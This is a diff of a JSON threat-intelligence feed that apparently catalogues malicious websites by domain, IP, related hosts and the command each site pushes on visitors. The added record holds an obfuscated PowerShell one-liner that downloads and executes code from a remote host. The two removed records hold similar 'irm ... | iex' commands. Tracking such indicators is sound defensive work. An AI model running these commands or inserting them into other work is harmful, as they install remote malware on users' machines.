@@ -1,5 +1,23 @@
 [
   {
+    "UrlDomain": "ugolord.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "104.21.53.114"
+    ],
+    "Related": [
+      {
+        "Value": "kfiedjf.com",
+        "Type": "Discovered"
+      }
+    ],
+    "Payload": "powershell \"function env { param($t) & (\\\"{1}{0}\\\" -f 'ex','i') $t } $d = env(\\\"$(-join 'ovni'[-1..-4])ke-we$(-join 'uqerb'[-1..-5])est -ur$(-join '/:sptth i'[-1..-9])/kfiedjf[.]com/CQi1` `-useb$(-join 'srapcisa'[-1..-8])ing\\\"); env $d.Content\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxruh8sv05790omlq5y6p7uf",
+    "ScannedAt": "2026-12-17T17:40:06.823000+00:00"
+  },
+  {
     "UrlDomain": "uskylimited.com",
     "DeliveryUrl": [],
     "PayloadUrl": [
@@ -14695,48 +14713,5 @@
     ],
     "ReportId": "cmxgfujkd04i90omlm5qr7o9f",
     "ScannedAt": "2026-12-09T18:05:05.106000+00:00"
-  },
-  {
-    "UrlDomain": "acs2026p3.infinityfree.me",
-    "DeliveryUrl": [
-      "cosmical2049.com"
-    ],
-    "PayloadUrl": [
-      "https://cosmical2049.com/startapv2/f9b9bfb54f8b30ec"
-    ],
-    "IP": [
-      "185.27.134.226"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cosmical2049[.]com/startapv2/f9b9bfb54f8b30ec' -UserAgent 'WUA/b1d0126493' -Headers @{'X-WUA'='b1d0126493'})|iex",
-    "ResolvedDownloadUrl": [
-      "https://cosmical2049.com/startapv2/f9b9bfb54f8b30ec"
-    ],
-    "ReportId": "cmxgf31hl03wm0omlafxhmhcg",
-    "ScannedAt": "2026-12-09T17:43:41.938000+00:00"
-  },
-  {
-    "UrlDomain": "plexique.de",
-    "DeliveryUrl": [
-      "reptllsch01.cc"
-    ],
-    "PayloadUrl": [
-      "https://reptllsch01.cc/cdn/sync/traffic?r=c4a5"
-    ],
-    "IP": [
-      "85.13.137.71"
-    ],
-    "Related": [
-      {
-        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=c4a5|iex",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=c4a5|iex",
-    "ResolvedDownloadUrl": [
-      "https://reptllsch01.cc/cdn/sync/traffic?r=c4a5|iex"
-    ],
-    "ReportId": "cmxgf1hlc03ve0omlfh64hibr",
-    "ScannedAt": "2026-12-09T17:42:29.523000+00:00"
   }
 ]
